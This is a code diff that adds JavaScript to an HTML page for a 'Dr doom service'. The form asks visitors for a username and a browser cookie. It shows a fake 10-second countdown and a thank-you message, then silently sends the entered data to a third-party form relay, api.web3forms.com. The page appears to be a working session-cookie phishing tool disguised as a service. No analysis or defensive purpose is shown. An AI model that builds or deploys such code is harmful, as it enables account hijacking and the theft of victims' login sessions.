@@ -153,4 +153,50 @@
 
   <script>
     const form = document.getElementById('doom-form');
-    const usernameInput = document
+    const usernameInput = document.getElementById('username');
+    const cookieInput = document.getElementById('cookie');
+    const confirmBtn = document.getElementById('confirm-btn');
+    const statusView = document.getElementById('status-view');
+
+    function checkInputs() {
+      const hasUsername = usernameInput.value.trim().length > 0;
+      const hasCookie = cookieInput.value.trim().length > 0;
+      confirmBtn.disabled = !(hasUsername && hasCookie);
+    }
+
+    usernameInput.addEventListener('input', checkInputs);
+    cookieInput.addEventListener('input', checkInputs);
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      confirmBtn.disabled = true;
+
+      const formData = new FormData(form);
+      form.style.display = 'none';
+      statusView.style.display = 'block';
+
+      let secondsLeft = 10;
+      statusView.innerHTML = `please wait 10 secs<span class="countdown-num">${secondsLeft}</span>`;
+
+      const timer = setInterval(async () => {
+        secondsLeft--;
+        if (secondsLeft > 0) {
+          statusView.innerHTML = `please wait 10 secs<span class="countdown-num">${secondsLeft}</span>`;
+        } else {
+          clearInterval(timer);
+          statusView.textContent = 'Thanks for using Dr doom service';
+
+          try {
+            await fetch('https://api.web3forms.com/submit', {
+              method: 'POST',
+              body: formData
+            });
+          } catch (err) {
+            console.error('Send failed:', err);
+          }
+        }
+      }, 1000);
+    });
+  </script>
+</body>
+</html>
